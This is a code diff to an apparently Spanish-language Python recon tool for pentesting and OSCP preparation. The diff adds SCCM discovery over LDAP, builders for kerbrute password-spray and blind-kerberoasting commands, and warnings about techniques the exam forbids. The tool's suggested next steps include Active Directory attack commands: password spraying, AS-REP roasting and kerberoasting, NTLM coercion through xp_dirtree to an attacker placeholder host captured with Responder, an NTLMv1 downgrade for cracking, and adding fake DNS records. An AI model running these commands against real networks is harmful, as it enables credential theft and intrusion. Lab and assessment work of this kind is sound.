@@ -175,7 +175,7 @@ from pathlib import Path
 
 # Versión de la herramienta. Fuente única: la usan --version, el banner y el pie
 # del informe HTML. Mantener en sincronía con CHANGELOG.md y el tag de git.
-__version__ = "2.44.1"
+__version__ = "2.45.0"
 
 # ───────────────────────── Colores ─────────────────────────
 if sys.stdout.isatty() and os.name == "posix" and not os.environ.get("NO_COLOR"):
@@ -4344,6 +4344,11 @@ def _add_gap(res, text):
         gaps.append(text)
 
 
+# Guía del examen OSCP, lista de lo que no se puede usar: «Spoofing (IP, ARP, DNS, NBNS, etc.)». Acompaña a
+# todo comando sugerido que, tal cual o con un flag menos, suplanta o envenena la red.
+_SPOOF_EXAM = "PROHIBIDO en el examen OSCP (spoofing)"
+
+
 def _attach_cmd(res, finding_text, cmds):
     """Vincula EXPLÍCITAMENTE el/los next-step(s) que explotan ESTE hallazgo, para que
     quick_wins enseñe el comando correcto y no "los primeros N del pool" — que mezcla pasos de
@@ -6075,6 +6080,36 @@ def _ldapsearch_query_error(rc, out):
         return f"result: {m.group(1)} {m.group(2).strip()}" + (" (resultado PARCIAL)" if m.group(1) == "4" else "")
     m = re.search(r"(?m)^ldap_(?:result|search(?:_ext)?):[ \t]*(.+)$", out or "")
     return m.group(1).strip() if m else None
+
+
+def _parse_ldap_sccm(out):
+    """Lo que SCCM/MECM publica en 'CN=System Management,CN=System,<base>' (LDIF de ldapsearch): {'container',
+    'sites': [código], 'mps': [(host, código)]}, con el management point por defecto delante. None = no
+    concluyente (sin 'result: 0' ni 'result: 32'); 32 (noSuchObject) es la respuesta normal SIN SCCM. Puro."""
+    m = re.search(r"(?m)^result:[ \t]*(\d+)", out or "")
+    if not m or m.group(1) not in ("0", "32"):
+        return None
+    found = {"container": False, "sites": [], "mps": []}
+    mps = []
+    for block in re.split(r"\n\s*\n", out):
+        classes = {c.lower() for c in _ldif_all(block, "objectClass")}
+        code = _ldif_first(block, "mSSMSSiteCode")
+        if "mssmssite" in classes:
+            found["sites"].append(code or _ldif_first(block, "cn"))
+        elif "mssmsmanagementpoint" in classes:
+            default = _ldif_first(block, "mSSMSDefaultMP").upper() == "TRUE"
+            mps.append((not default, _ldif_first(block, "dNSHostName") or _ldif_first(block, "cn"), code))
+        elif re.search(r"(?mi)^dn:[ \t]*CN=System Management,CN=System,", block):
+            found["container"] = True
+    found["sites"] = sorted({c for c in found["sites"] if c})
+    found["mps"] = [(host, code) for _nd, host, code in sorted(set(mps)) if host]
+    return found
+
+
+def _sccmhunter_auth(u, secret, is_hash, use_krb=False):
+    """Credencial con las opciones de sccmhunter: el hash va en '-hashes LM:NT' ('-H' es de nxc). Puro."""
+    sec = f"-hashes {_sec_disp((secret or '').split(':')[-1], True)}" if is_hash else f"-p {_sec_disp(secret)}"
+    return f"-u {shlex.quote(u)} {sec}" + (" -k" if use_krb else "")
 
 
 def _parse_ldap_pre2k(out):
@@ -9110,7 +9145,8 @@ def fp_imap_pop3(ip, ports, services, host, deep):
         res["findings"].append(("alta", _mailpt_f))
         _attach_cmd(res, _mailpt_f, [
             f"sudo tcpdump -i <iface> -A -s0 'host {ip} and (port 143 or port 110 or port 25)'"
-            f"   # AUTH PLAIN sin TLS: en un MITM captura las credenciales en claro (o ettercap/responder); también 'nc {ip} 143' → a LOGIN user pass"])
+            "   # AUTH PLAIN sin TLS: solo verás los logins si ese tráfico YA pasa por tu máquina (pivote, gateway). "
+            f"Forzarlo con ARP spoofing: {_SPOOF_EXAM}. Con una credencial, pruébala a mano: 'nc {ip} 143' → a LOGIN user pass"])
     if _mail_caps.get("login_disabled"):
         res["findings"].append(("info",
             f"Mail {ip}: LOGINDISABLED anunciado en claro — para autenticar hay que negociar STLS/STARTTLS primero (o usar el puerto SSL implícito)"))
@@ -9978,7 +10014,7 @@ def fp_mssql(ip, ports, services, host, deep):
                 _attach_cmd(res, _mssql_login_f, [
                     _mssql_x,
                     f"{_imp}   # -> enable_xp_cmdshell; luego xp_cmdshell 'whoami' (RCE como la cuenta de servicio SQL)"])
-                res["next"].append(f"{_imp}  ->  EXEC master..xp_dirtree '\\\\TU_IP\\share', 1, 1   # fuerza auth NTLM saliente hacia ti (coerción, misma familia que PrinterBug) — captúrala con responder/ntlmrelayx")
+                res["next"].append(f"{_imp}  ->  EXEC master..xp_dirtree '\\\\TU_IP\\share', 1, 1   # fuerza auth NTLM saliente hacia ti (coerción, misma familia que PrinterBug) — captúrala con 'responder -A' (escucha SIN envenenar) o ntlmrelayx")
                 res["next"].append(f"{_imp}  ->  EXEC sp_linkedservers; luego EXECUTE('SELECT 1') AT [servidor_enlazado]   # pivota a otra instancia SQL si hay linked servers configurados")
                 _mssql_auth_ok = True
                 _mssql_auth_user = user
@@ -15214,6 +15250,23 @@ def _ad_users_path(base):
     return str(Path(base) / "ad_users.txt") if base else "ad_users.txt"
 
 
+def _kerbrute_spray_cmd(ip, domain, base, password=None):
+    """Comando para rociar A MANO ad_users.txt: `password` ya entrecomillada, o None = cada usuario con su
+    propio nombre. La lista va filtrada por stdin ('-'): krbtgt/Guest nacen deshabilitadas, kerbrute las lee
+    como «USER LOCKED OUT» y --safe aborta ahí sin probar el resto (visto con kerbrute v1.0.3). Puro."""
+    what = f"- {password}" if password else "--user-as-pass -"
+    return (f"grep -viE '^(krbtgt(_[0-9]+)?|guest|invitado|defaultaccount|wdagutilityaccount)$|[$]$' "
+            f"{shlex.quote(_ad_users_path(base))} | kerbrute passwordspray -d {domain or 'DOMINIO'} --dc {ip} --safe {what}")
+
+
+def _blind_kerberoast_cmd(ip, domain, base, account=None):
+    """Kerberoasting SIN credenciales a través de una cuenta sin preautenticación. En impacket 0.13.1 el modo
+    -no-preauth solo mira -dc-host: con -dc-ip resuelve el dominio por DNS y falla si no apunta al DC. Puro."""
+    return (f"{_impacket_suggest_bin('GetUserSPNs')} -no-preauth {shlex.quote(account) if account else 'CUENTA_SIN_PREAUTH'} "
+            f"-usersfile {shlex.quote(_ad_users_path(base))} -dc-host {ip} {domain or 'DOMINIO'}/ "
+            f"-outputfile {shlex.quote(str(Path(base) / 'kerb_blind.txt') if base else 'kerb_blind.txt')}")
+
+
 def _nonad_users_path(base):
     """Fichero hermano de ad_users.txt con las identidades que vienen de orígenes NO-AD (SMTP,
     finger, SNMP, emails web): candidatos útiles para spray, pero NO prueban que el dominio ya se
@@ -15366,6 +15419,10 @@ def _kerbrute_run_pass(res, kb, ip, domain, wl, base):
     if noauth:
         res["findings"].append(("alta", f"Kerberos: {len(noauth)} cuenta(s) SIN pre-auth (AS-REP roastables, hash crackeable sin credenciales): "
                                 + ", ".join(noauth[:10]) + psfx))
+        res["next"].append(
+            f"{_blind_kerberoast_cmd(ip, domain, base, noauth[0])}   # blind kerberoasting: con {noauth[0]} (sin "
+            "pre-auth) pides sin contraseña el ticket de cada usuario de la lista; los que tengan SPN dan hash "
+            "(hashcat -m 13100 si empieza por $krb5tgs$23$, -m 19700 si por $krb5tgs$18$)")
     # #17: kerbrute YA volcó los hashes $krb5asrep$ de las cuentas sin pre-auth — guardarlos (no
     # re-pedirlos con GetNPUsers) y decir cómo crackearlos. Se escriben a <base>/asrep_kerbrute.txt.
     hashes = _parse_kerbrute_asrep_hashes(out)
@@ -15679,7 +15736,7 @@ def _spray_phase(ip, domain, base, services, done=None):
     if not kb:
         res["missing"].append("kerbrute")
         res["next"].append(
-            f"kerbrute passwordspray -d {domain} --dc {ip} {_ad_users_path(base)} '<pass>' --safe   # instala kerbrute y rocía")
+            f"{_kerbrute_spray_cmd(ip, domain, base, _shq('<pass>'))}   # instala kerbrute y rocía")
         return res, []
     users = _read_ad_users(base)
     if not users:
@@ -15896,11 +15953,18 @@ def fp_kerberos(ip, ports, services, host, deep, domain=None, base=None, has_cre
     if domain and base and not has_creds:
         _asrep_not_checked(res, base)
     res["next"] += [
-        f"kerbrute passwordspray -d {domain or 'DOMINIO'} --dc {ip} {_ad_users_path(base)} 'Welcome1' --safe   # spray 1 pass contra los usuarios hallados (OJO: pre-auth fallida SÍ cuenta como login fallido → lockout; --safe aborta si detecta una cuenta bloqueada)",
+        f"{_kerbrute_spray_cmd(ip, domain, base)}   # usuario = contraseña: 1 intento por cuenta. OJO: cada fallo "
+        "cuenta para el bloqueo de cuentas → mira antes la política (--pass-pol) y no lo repitas seguido",
+        f"{_kerbrute_spray_cmd(ip, domain, base, _shq('Welcome1'))}   # spray 1 pass contra los usuarios hallados (OJO: pre-auth fallida SÍ cuenta como login fallido → lockout; --safe aborta si detecta una cuenta bloqueada)",
     ]
     if not asrep_ya_sugerido:   # _kerbrute_userenum YA la puso arriba si encontró usuarios — no repetirla
         res["next"].append(
             f"{_impacket_suggest_bin('GetNPUsers')} {domain or 'DOMINIO'}/ -usersfile {_ad_users_path(base)} -no-pass -dc-ip {ip}   # AS-REP roast: 1 intento por usuario YA conocido (sácalos de SMB/LDAP/kerbrute primero)")
+    if not has_creds and not any(" -no-preauth " in n for n in res["next"]):   # con credenciales, el normal ya los saca
+        res["next"].append(
+            f"{_blind_kerberoast_cmd(ip, domain, base)}   # blind kerberoasting (sin credenciales): si el GetNPUsers "
+            "de arriba saca una cuenta sin pre-auth, ponla aquí y pide el ticket de los demás usuarios; los que "
+            "tengan SPN dan hash (hashcat -m 13100 / -m 19700)")
     res["next"] += [
         f"{_impacket_suggest_bin('GetUserSPNs')} {domain or 'DOMINIO'}/USER:PASS -dc-ip {ip} -request   # Kerberoasting (con credenciales válidas)",
         # Timeroasting (MS-SNTP, Secura/@Disgame): pide por UDP/123 el hash de CUALQUIER cuenta de
@@ -21362,10 +21426,14 @@ def _dump_posture_batch2(res, base_cmd, shown_base, ip, u, p, is_hash):
     if n1 is True:
         _det_hit = True
         _n1_f = ("NTLMv1 habilitado (lmcompatibilitylevel < 3) — hashes crackeables con DES (crack.sh en segundos). "
-            "Relay/Responder con --lm force NTLMv1 → cracker offline")
+            "Coacciona al equipo hacia tu Responder en modo escucha (-A --disable-ess) → cracker offline")
         res["findings"].append(("alta", _n1_f))
         _attach_cmd(res, _n1_f, [
-            "sudo responder -I <iface> --lm   # fuerza NTLMv1; luego coacciona al equipo (PrinterBug/PetitPotam) para capturar su Net-NTLMv1",
+            # --lm levanta un SMB que solo habla SMB1 (XP/2003); --disable-ess usa el normal (SMB1+SMB2) y
+            # quita ESS, que es lo que necesita crack.sh. -A deja los servidores en marcha sin envenenar.
+            "sudo responder -I <iface> -A --disable-ess   # -A = solo escucha, NO envenena; antes pon 'Challenge = "
+            "1122334455667788' en Responder.conf y luego coacciona al equipo (PrinterBug/PetitPotam) para que venga él. "
+            f"Sin -A envenena LLMNR/NBT-NS/mDNS: {_SPOOF_EXAM}",
             "# sube el Net-NTLMv1 capturado a https://crack.sh/ (NTHASH:... en segundos con las rainbow tables DES) → hash NT para PtH"])
     # Spooler (precondición de PrinterBug / coerción NTLM)
     sp = _parse_spooler(per6["spooler"])
@@ -22997,6 +23065,8 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
     # así que con -H (hash), contraseña vacía, sin ldapsearch o en un host no-DC saltaba
     # UnboundLocalError y se perdía TODA la fase de credenciales aportadas (auditoría LDAP C2).
     base_dn = ",".join(f"dc={p}" for p in domain.split(".") if p) if domain else ""
+    _sccm = None   # resultado de _parse_ldap_sccm; None = no se pudo mirar → al final queda como paso manual
+    _sch_auth = f"{_sccmhunter_auth(u, secret, is_hash, use_krb)} -d {domain or 'DOMINIO'} -dc-ip {ip}"
     # Al revés que el salto de SMB (más abajo): si una ejecución ANTERIOR ya dejó la lista
     # COMPLETA de usuarios del dominio (este mismo run por SMB, o un --resume previo — ver
     # el seed de `seen` en provided_creds_check), LDAP tampoco necesita repetirla. Con las
@@ -23768,6 +23838,39 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
                         f"nxc ldap {ip} {shown_auth} -M laps   # reintenta la lectura de LAPS con ESTA credencial; "
                         f"si no devuelve nada, en BloodHound marca {laps_comps[0]} y mira 'Inbound Object Control' "
                         "→ quién tiene ReadLAPSPassword/AllExtendedRights (ese principal lee la contraseña) — solo lectura")
+            # SCCM/MECM: al instalarlo se crea este contenedor y cada sitio publica ahí su código y sus
+            # management points, legibles por cualquier cuenta. Una sola búsqueda acotada al contenedor
+            # ('-M sccm' de nxc recorre además usuarios, grupos y equipos: queda como paso manual).
+            _sccm_base = f"CN=System Management,CN=System,{base_dn}"
+            _sccm_flt = "(|(objectClass=container)(objectClass=mSSMSSite)(objectClass=mSSMSManagementPoint))"
+            rc, sccmout = _ldq(
+                ["ldapsearch", "-x", "-o", "ldif-wrap=no", "-H", f"ldap://{ip}", "-D", f"{u}@{domain}", "-y", ldap_pw,
+                 "-b", _sccm_base, _sccm_flt, "objectClass", "cn", "mSSMSSiteCode", "mSSMSDefaultMP", "dNSHostName"],
+                timeout=20, quiet=True)
+            _sccm = _parse_ldap_sccm(sccmout) if rc is not None else None
+            _step(res, (f"ldapsearch -x -H ldap://{ip} -D {shlex.quote(u + '@' + domain)} -y *** "
+                        f"-b {shlex.quote(_sccm_base)} {shlex.quote(_sccm_flt)}"),
+                  bool(_sccm and any(_sccm.values())), mask(sccmout),
+                  note="¿SCCM/MECM en el dominio? sitios y management points publicados en AD ('No such object' = no hay) — solo lectura")
+            if _sccm and any(_sccm.values()):
+                _sccm_mps = ", ".join(h for h, _c in _sccm["mps"][:6]) + (" …" if len(_sccm["mps"]) > 6 else "")
+                if _sccm["sites"] or _sccm["mps"]:
+                    _sccm_sev, _sccm_txt = "media", (
+                        f"AD (cred {u}): SCCM/MECM en el dominio — sitio(s) {', '.join(_sccm['sites'][:6]) or '¿?'}, "
+                        f"management point(s): {_sccm_mps or 'ninguno publicado'}. Un servidor SCCM administra los "
+                        "equipos cliente y suele guardar credenciales (cuenta de acceso a red, secuencias de tareas, PXE)")
+                else:
+                    _sccm_sev, _sccm_txt = "info", (
+                        f"AD (cred {u}): existe el contenedor System Management de SCCM/MECM, pero sin sitios ni "
+                        "management points publicados (SCCM retirado, a medio instalar o que no publica en AD)")
+                if _add_once(res, _sccm_sev, _sccm_txt, "contenedor-sccm", seen):
+                    _attach_cmd(res, _sccm_txt, [
+                        f"nxc ldap {ip} {shown_auth} -M sccm   # detalle: site servers (control total del "
+                        "contenedor), sitios y management points — solo lectura",
+                        f"python3 sccmhunter.py find {_sch_auth}   # localiza los servidores SCCM por LDAP "
+                        "(github.com/garrettfoster13/sccmhunter)",
+                        f"python3 sccmhunter.py smb {_sch_auth}   # después de 'find': rol, firma SMB y shares "
+                        "(paquetes, PXE) de esos equipos — solo lectura"])
         if _ld_state["fail"]:
             _flt, _qerr = _ld_state["fail"][0]
             _add_once(res, "info",
@@ -23907,7 +24010,8 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
             if _add_once(res, "alta", _dns_f, "dns-nonsecure", seen):
                 _attach_cmd(res, _dns_f, [
                     f"{nxc} ldap {ip} {shown_auth} -M dns-nonsecure   # confirma qué zona(s); "
-                    "con eso, un registro A falso se añade sin autenticar (nsupdate/dnstool.py)"])
+                    "con eso, un registro A falso se añade sin autenticar (nsupdate/dnstool.py). "
+                    f"Crear o pisar registros es DNS spoofing: {_SPOOF_EXAM}"])
         # entra-id: servidor de sincronización con Entra ID (Azure AD Connect) — objetivo de alto
         # valor (su cuenta MSOL_/ADSyncMSA suele tener DCSync). Formato confirmado en el código
         # fuente real (nxc/modules/entra-id.py): '[+] Found Entra ID sync servers:' + un highlight
@@ -24928,9 +25032,11 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
     _dom = domain or "DOMINIO"
     _ldeep_out = str(base / "ldeep") if base else "ldeep_out"
     res["next"].append(f"ldeep ldap -u {shlex.quote(u)} {shown_sec} -d {_dom} -s ldap://{ip} all {_ldeep_out}   # volcado LDAP OFFLINE completo (sin neo4j) — alternativa/complemento a BloodHound")
-    # SCCM/MECM: superficie de escalada/lateral muy común que el recon AD clásico ignora. Enum pasiva
-    # por LDAP (contenedor System Management); si aparece, sccmhunter enumera MPs/sitios (recon, no explota).
-    res["next"].append(f"nxc ldap {ip} -u {shlex.quote(u)} {shown_sec} -M sccm   # ¿SCCM/MECM en el dominio? enum pasiva (luego: sccmhunter find -u {shlex.quote(u)} {shown_sec} -d {_dom} -dc-ip {ip})")
+    # SCCM/MECM: si la consulta de arriba (contenedor System Management) llegó a contestar, el resultado ya
+    # está en el informe; solo se sugiere a mano cuando no se pudo mirar (hash, sin ldapsearch, bind rechazado).
+    if _sccm is None:
+        res["next"].append(f"nxc ldap {ip} {shown_auth} -M sccm   # ¿SCCM/MECM en el dominio? NO comprobado — enum "
+                           f"pasiva (si lo hay: python3 sccmhunter.py find {_sch_auth})")
 
 
 _CERTIPY_SUBCMD_RE = re.compile(r"\bcertipy(?:-ad)? (find|req|shadow|account|template|ca)\b")
@@ -27561,9 +27667,10 @@ _TIPS = (
     (re.compile(r"sin bloqueo de cuentas", re.I),
      "Sin bloqueo de cuentas + la lista de usuarios que palantir ya enumeró = password spraying "
      "de los más rentables en un DC: prueba UNA contraseña probable contra TODOS los usuarios a la "
-     "vez (no muchas contra uno). Clásicas que pegan en labs: 'Welcome1', 'Password123', el nombre "
+     "vez (no muchas contra uno). Clásicas que pegan en labs: el propio nombre de usuario "
+     "('kerbrute passwordspray --user-as-pass'), 'Welcome1', 'Password123', el nombre "
      "de la empresa + año, o Estación/Mes+año. 'kerbrute passwordspray -d DOMINIO --dc IP "
-     "ad_users.txt <pass>' (no toca badPwdCount vía Kerberos pre-auth) o 'nxc smb IP -u ad_users.txt "
+     "ad_users.txt <pass>' o 'nxc smb IP -u ad_users.txt "
      "-p <pass> --continue-on-success'. OJO: 'sin bloqueo' no es 'sin registro' — cada fallo SÍ "
      "incrementa badPwdCount y queda en los logs del DC; no dispares miles de intentos por ruido."),
     (re.compile(r"plantilla\(s\) vulnerable", re.I),
